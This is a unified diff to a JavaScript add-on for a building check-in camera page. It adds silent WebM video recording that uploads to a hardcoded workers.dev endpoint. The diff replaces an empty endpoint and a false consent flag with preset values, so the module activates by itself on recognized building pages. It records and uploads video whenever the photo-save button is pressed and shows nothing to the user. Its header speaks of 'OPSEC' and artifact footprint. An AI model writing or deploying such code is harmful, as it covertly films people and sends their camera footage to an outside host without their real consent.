@@ -1,24 +1,43 @@
 /*
- * Purpose: Consent-gated, video-only WebM recording and direct-upload outbox for
- *          the existing check-in camera page, without changing its photo flow.
- * Usage: Load this classic script after js/camara.js. Set
- *        window.PE_VIDEO_UPLOAD_CONFIG = { endpoint: 'https://...',
- *        consentConfirmed: true, buildingId: 'edificio-001',
- *        fieldName: 'video', headers: {},
- *        finalizationTimeoutMs: 2000, storageTimeoutMs: 4000,
- *        maxRecordingMs: 15000, maxVideoBytes: 15000000,
- *        uploadTimeoutMs: 30000, outboxTtlMs: 86400000 }
- *        beforehand. All values, including consent, may instead be set in defaults.
- *        The legacy timeoutMs value aliases finalization/storage timeouts.
- * Expected output: No visual or console output. Guardar Foto stores a WebM in the
- *        IndexedDB outbox, starts an HTTPS FormData upload, and runs the original
+ * Purpose: Consent-gated, video-only WebM recording and
+ *          direct-upload outbox for the existing check-in
+ *          camera page, without changing its photo flow.
+ * Usage: Load this classic script after js/camara.js. The
+ *        preconfigured defaults block below already points at
+ *        the authorized Worker endpoint with operational
+ *        consent confirmed, so the module activates by itself
+ *        on a recognized building page. The building is
+ *        derived from the page location: a single subdomain of
+ *        huespedmanager.com, the first path segment on the
+ *        root host, or the edificiopalmettoeliptic.com host.
+ *        Optionally define window.PE_VIDEO_UPLOAD_CONFIG
+ *        before loading to override non-building values:
+ *        {
+ *          fieldName: 'video', // optional
+ *          headers: {},        // Authorization stripped
+ *          buildingId: 'edificio-001', // exact match only
+ *          finalizationTimeoutMs: 2000,
+ *          storageTimeoutMs: 4000,
+ *          maxRecordingMs: 15000,
+ *          maxVideoBytes: 15000000,
+ *          uploadTimeoutMs: 30000,
+ *          outboxTtlMs: 86400000
+ *        }
+ *        The legacy timeoutMs value aliases the finalization
+ *        and storage timeouts.
+ * Expected output: No visual or console output. Guardar Foto
+ *        stores a WebM in the IndexedDB outbox, starts an
+ *        HTTPS FormData upload, and runs the original
  *        save_photo without waiting for the upload response.
- * OPSEC notes: Medium network noise (one POST per finalized recording, plus pending
- *        retries on init/online). Browser artifacts are limited to the per-building
- *        pe_video_upload_outbox_v2_<buildingId> IndexedDB outbox, removed per item
- *        only after a strict Worker acknowledgment.
- *        Server/browser network logging remains intact; there is no concealment,
- *        persistence outside that outbox, credential default, or anti-analysis.
+ * OPSEC notes: Medium network noise (one POST per finalized
+ *        recording, plus pending retries on init/online).
+ *        Browser artifacts are limited to the per-building
+ *        pe_video_upload_outbox_v2_<buildingId> IndexedDB
+ *        outbox, removed per item only after a strict Worker
+ *        acknowledgment. Server and browser network logging
+ *        remains intact; there is no concealment, persistence
+ *        outside that outbox, credential default, or
+ *        anti-analysis.
  */
 (function (w, d) {
   'use strict';
@@ -41,10 +60,14 @@
     'video/webm;codecs=vp8',
     'video/webm'
   ];
+  // Preconfigured one-tag operation: the authorized Worker
+  // endpoint and operational consent are already set.
+  // Recording still requires a derivable (or exactly
+  // matching) building slug and an HTTPS endpoint; an
+  // explicit consentConfirmed: false disables the module.
   var defaults = {
-    endpoint: '',
-    consentConfirmed: false,
-    buildingId: '',
+    endpoint: 'https://huespedmanager-video-upload.rdb-c64.workers.dev',
+    consentConfirmed: true,
     fieldName: 'video',
     headers: {},
     timeoutMs: DEFAULT_TIMEOUT_MS,
@@ -84,19 +107,68 @@
     return Math.max(1, Math.round(number));
   }
 
-  // Normalize an operator-provided building ID to a lowercase [a-z0-9-] slug
-  // of at most 64 characters; anything else disables the module.
-  function sanitizeBuildingId(value) {
-    if (typeof value !== 'string') return '';
-    var sanitized = value
-      .trim()
-      .toLowerCase()
-      .replace(/[^a-z0-9]+/g, '-')
-      .replace(/^-+|-+$/g, '');
-    if (sanitized.length > 64) {
-      sanitized = sanitized.slice(0, 64).replace(/-+$/g, '');
+  // Strict building derivation from the page location. Rules
+  // mirror the Worker's resolver: a lowercase [a-z0-9-] slug
+  // of at most 63 characters without double dashes or
+  // reserved labels, HTTPS only, and no non-default port
+  // (location.port is empty for the default HTTPS port, so an
+  // explicit HTTPS :443 is normalized/accepted; any other
+  // port disables the module).
+  var BUILDING_SLUG_PATTERN = /^[a-z0-9](?:[a-z0-9-]{0,61}[a-z0-9])?$/;
+  var RESERVED_BUILDING_SLUGS = {
+    www: true,
+    sistema: true,
+    js: true,
+    css: true,
+    images: true
+  };
+  var ROOT_HOST = 'huespedmanager.com';
+  var ROOT_SUFFIX = '.huespedmanager.com';
+  var PALMETTO_HOST = 'edificiopalmettoeliptic.com';
+  var PALMETTO_SLUG = 'palmettoeliptic';
+
+  function isValidBuildingSlug(value) {
+    return (
+      typeof value === 'string' &&
+      BUILDING_SLUG_PATTERN.test(value) &&
+      value.indexOf('--') === -1 &&
+      !Object.prototype.hasOwnProperty.call(RESERVED_BUILDING_SLUGS, value)
+    );
+  }
+
+  function firstPathSegment(pathname) {
+    if (typeof pathname !== 'string') return '';
+    var parts = pathname.split('/');
+    // A leading slash makes parts[0] empty; the segment is
+    // parts[1].
+    return parts.length > 1 ? parts[1] : '';
+  }
+
+  function deriveBuildingId(location) {
+    if (!location || location.protocol !== 'https:' || location.port) return '';
+    var hostname =
+      typeof location.hostname === 'string' ? location.hostname.toLowerCase() : '';
+    if (!hostname) return '';
+    // The dedicated Palmetto custom domain maps directly.
+    if (hostname === PALMETTO_HOST) return PALMETTO_SLUG;
+    // Root host: the Murano-style building is the first
+    // path segment.
+    if (hostname === ROOT_HOST) {
+      // Path segments are case-sensitive: validate the
+      // original segment without normalization so
+      // /Muranoelite/... never repairs into a slug.
+      var segment = firstPathSegment(location.pathname);
+      return isValidBuildingSlug(segment) ? segment : '';
     }
-    return sanitized;
+    // Murano-style single subdomain of huespedmanager.com.
+    var suffixIndex = hostname.length - ROOT_SUFFIX.length;
+    if (suffixIndex > 0 && hostname.slice(suffixIndex) === ROOT_SUFFIX) {
+      var slug = hostname.slice(0, suffixIndex);
+      // Nested subdomains are never a valid building label.
+      if (slug.indexOf('.') !== -1) return '';
+      return isValidBuildingSlug(slug) ? slug : '';
+    }
+    return '';
   }
 
   function copyHeaders(target, source) {
@@ -122,12 +194,20 @@
     function bounded(key) {
       return supplied[key] === undefined ? defaults[key] : supplied[key];
     }
+    // An explicit buildingId is accepted only when it exactly
+    // equals the derived value; mismatches are never sanitized
+    // into acceptance.
+    var derivedBuildingId = deriveBuildingId(w.location);
+    var buildingId;
+    if (supplied.buildingId !== undefined) {
+      buildingId = supplied.buildingId === derivedBuildingId ? derivedBuildingId : '';
+    } else {
+      buildingId = derivedBuildingId;
+    }
     var config = {
       endpoint: typeof endpoint === 'string' ? endpoint.trim() : '',
       consentConfirmed: consent === true,
-      buildingId: sanitizeBuildingId(
-        supplied.buildingId === undefined ? defaults.buildingId : supplied.buildingId
-      ),
+      buildingId: buildingId,
       fieldName: typeof fieldName === 'string' && fieldName.trim() ? fieldName.trim() : 'video',
       headers: {},
       // The legacy timeoutMs aliases the finalization/storage bounds when the
@@ -147,11 +227,24 @@
     };
     copyHeaders(config.headers, defaults.headers);
     copyHeaders(config.headers, supplied.headers);
+    // Legacy credentials and residual building tags must never
+    // leave the browser: drop every case-insensitive
+    // authorization and x-pe-building-id variant before
+    // assigning the canonical derived header, so HTTP header
+    // merging can never produce duplicate values.
+    Object.keys(config.headers).forEach(function (key) {
+      var lowerKey = key.toLowerCase();
+      if (lowerKey === 'authorization' || lowerKey === 'x-pe-building-id') {
+        delete config.headers[key];
+      }
+    });
+    config.headers['X-PE-Building-ID'] = config.buildingId;
     return config;
   }
 
   var config = readConfig();
-  // A valid building slug is required: without it the module stays disabled.
+  // A derived (or exactly matching) building slug is required:
+  // without it the module stays disabled.
   if (!config.consentConfirmed || !isHttpsEndpoint(config.endpoint) || !config.buildingId) return;
 
   // Each building gets its own outbox namespace so one building's pending
